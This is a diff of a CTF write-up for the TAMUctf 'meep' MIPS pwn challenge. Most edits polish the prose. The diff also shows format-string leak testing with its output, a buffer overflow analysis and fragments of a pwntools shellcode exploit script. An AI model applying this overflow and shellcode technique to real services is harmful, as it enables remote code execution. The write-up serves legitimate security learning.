@@ -1,5 +1,5 @@
 ---
-title: "[TAMUctf] meep writeup"
+title: "[TAMUctf] meep Write-up"
 published: 2026-03-25
 description: An analysis of the TAMUctf meep challenge.
 category: CTF
@@ -7,12 +7,12 @@ tags: [CTF, writeup, mips, tamuctf]
 draft: false
 ---
 
-# [TAMUctf] - meep
+# [TAMUctf] meep
 
 ## Problem Overview
 
 - **Category**: pwn
-- **Topic**: ROP in mips (but not in FSB lol)
+- **Topic**: Return-oriented programming (ROP) on MIPS and the role of a format string bug (FSB)
 
 ## Problem Description
 
@@ -20,7 +20,7 @@ draft: false
 
 <!--more-->
 ---
-### Problem file (`Dockerfile`)
+### Challenge Files: `Dockerfile`
 ```dockerfile
 FROM debian:bookworm-slim
 
@@ -47,10 +47,9 @@ EXPOSE 1234 9001
 ENTRYPOINT ["/entrypoint.sh"]
 ```
 
-It seems appropriate to use these two ports, `1234` and `9001`.
-And when running the container, you need to set a flag file.
+The container exposes ports `1234` and `9001`. The setup also requires a flag file.
 
-### Problem file (`entrypoint.sh`)
+### Challenge Files: `entrypoint.sh`
 ```bash
 #!/bin/sh
 
@@ -63,9 +62,9 @@ else
     exec qemu-mips-static./meep
 ```
 
-Of course, there is a convenient debugging mode like this, so there is no reason not to use it.
+I used the debug mode provided by the entrypoint script.
 
-### Problem file (`Makefile.debug`)
+### Challenge Files: `Makefile.debug`
 ```makefile
 NAME := meep
 
@@ -85,21 +84,18 @@ run:
 	docker $(DOCKER_GLOBAL) run --rm -it -e DEBUG=1 -p $(GDB_PORT):$(GDB_PORT) -p $(VULN_PORT):$(VULN_PORT) --name $(NAME) $(NAME)
 ```
 
-The first time I properly used `Makefile` was in the 5th grade of elementary school.
-For C projects, I invoke the required command directly instead.
+I first used a `Makefile` in fifth grade. For C projects, I generally run the required commands directly.
 
-In addition, there is a `libc, ld` file for `ROP` in `lib-mips/`.
-There is `solver-template.py` with connection information.
+The `lib-mips/` directory contains `libc` and `ld` for use with ROP. The `solver-template.py` file supplies the connection details.
 
 ---
-# static analysis
+# Static Analysis
 ```bash
 $ file meep 
 meep: ELF 32-bit MSB executable, MIPS, MIPS32 rel2 version 1 (SYSV), dynamically linked, interpreter /lib/ld.so.1, BuildID[sha1]=140b4551e8ece2ef8f59a9b207d175713dc18e8f, for GNU/Linux 3.2.0, with debug_info, not stripped
 ```
 
-The binary is unstripped but contains no useful debug information.
-it seems like we are analyzing the binary of the 32-bit MIPS architecture.
+The binary is an unstripped 32-bit MIPS executable. Although it contains debug information, I found little of it useful.
 
 ```bash
 $ checksec --file=./meep
@@ -116,10 +112,9 @@ $ checksec --file=./meep
     Debuginfo:  Yes
 ```
 
-Sounds easy? Let’s solve it with `ROP` as well.
+I initially planned to use `ROP`.
 
-If you open it with **Gidra**, it is roughly a socket communication program.
-I knew.
+As expected, **Ghidra** showed that the program communicates over a socket.
 
 ## `main()`
 ```c
@@ -136,11 +131,9 @@ I knew.
       } while( true );
 ```
 
-Only the important parts were taken.
-`dup2` is socket communication, so it means that `stdin/out/err` will be handled well through the socket.
+The excerpt shows the main connection loop. The calls to `dup2` redirect `stdin`, `stdout`, and `stderr` to the socket.
 
-Welcome from `greet()`,
-`diagnostics()` receives additional input.
+`greet()` handles the greeting, and `diagnostics()` reads a second input.
 
 ## `greet()`
 ```c
@@ -159,9 +152,7 @@ void greet(_func_int_char_ptr *logger)
 }
 ```
 
-`BOF` occurs by default, and there is no particular protection technique.
-Just cover the buffer and then cover the 4 bytes saved fp.
-Cover ret and you're done.
+The function permits a buffer overflow (`BOF`). With no relevant protection in place, the overflow can extend past the buffer and the four-byte saved frame pointer to the return address.
 
 ## `diagnostics()`
 ```c
@@ -185,20 +176,17 @@ void diagnostics(void)
 }
 ```
 
-Here too, just enter the value without spaces before and after.
+I used input without leading or trailing spaces for `diagnostics()`.
 
-Since input is received twice in total,
-1. **Leak to FSB**
-2. **RET2Shellcode** or **ROP** are possible.
+The program accepts two inputs, which suggested a two-stage approach:
+1. **Disclose a value through the format string bug (FSB).**
+2. **Use RET2Shellcode or ROP.**
 
-How to use gadgets in `mips`, while there is little knowledge about assembly
-I thought there was not much difference in `FSB`, so I turned it this way.
-
-According to what the test taker said, it was...
+I had limited experience with `mips` assembly and ROP gadgets. I expected the format string behavior to be more familiar across architectures, so I investigated the `FSB` first.
 
 ---
-# Dynamic analysis
-## Leak around the stack with FSB
+# Dynamic Analysis
+## Stack Disclosure Through the Format String Bug
 ```bash
 # test
 for i in range(6, 20):
@@ -210,13 +198,11 @@ for i in range(6, 20):
    print(a.decode().split())
    p.close()
 ```
-I thought that usually quite significant values ​​appeared before the 20th factor.
-(Actually, I have played it up to the 90th time at most.)
+I expected useful values among the first 20 arguments. In earlier tests, I had examined positions as high as 90.
 
-Of course, before turning, put `A * 4` and add several %p.
-I also looked to see where it was stored.
+Before running the loop, I used `A * 4` followed by several `%p` specifiers to locate the input.
 
-it is basically located around the 6th position, so starting from that location...
+The input appeared near the sixth position, so I began there.
 
 ```bash
 [+] Opening connection to localhost on port 9001: Done
@@ -262,7 +248,7 @@ it is basically located around the 6th position, so starting from that location.
 ['(nil)']
 ```
 
-Quite significant results were obtained.
+Several values resembled addresses in the following stack excerpt:
 
 ```bash
 ─────────────────────────────────────────────────────────────────────────────[ STACK ]─────────────────────────────────────────────────────────────────────────────
@@ -271,23 +257,14 @@ Quite significant results were obtained.
 Roughly this information
 ```
 
-The stack side address is
-`%9$p`, `%12$p` << it is on this side.
+Both `%9$p` and `%12$p` yielded stack addresses. I chose `%12$p` as a reference point because it corresponded to the saved frame pointer (`saved fp`).
 
-However, since `%12$p` is the address `saved fp`, it was decided that the meaning of the reference point was also clear.
-The resulting write primitive can be summarized as follows.
-
-
-After leaking `saved fp` like this,
-Go to `diagnostics()` and enter it.
-
-We can just manipulate the frame here and get it over with.
-It was a problem that reminded me of solving a dream hack?
+After obtaining `saved fp`, I supplied the second input to `diagnostics()`. The resulting write allowed me to modify the stack frame. This approach reminded me of a Dreamhack challenge.
 
 Because NX is disabled, I generated MIPS shellcode with pwntools.
 
 ---
-# PWN!
+# Exploit Script
 ```py
 #!/usr/bin/env python3
 from pwn import *
@@ -344,7 +321,6 @@ s(sc.ljust(140)+p32(cmd))
 p.interactive()
 ```
 
-+) Reviews
++) Reflections
 
-For this CTF, I had to leave the skills classes to my friends.
-Then it exploded.
+For this CTF, I had to leave the skills classes to my friends. The arrangement did not go as planned.
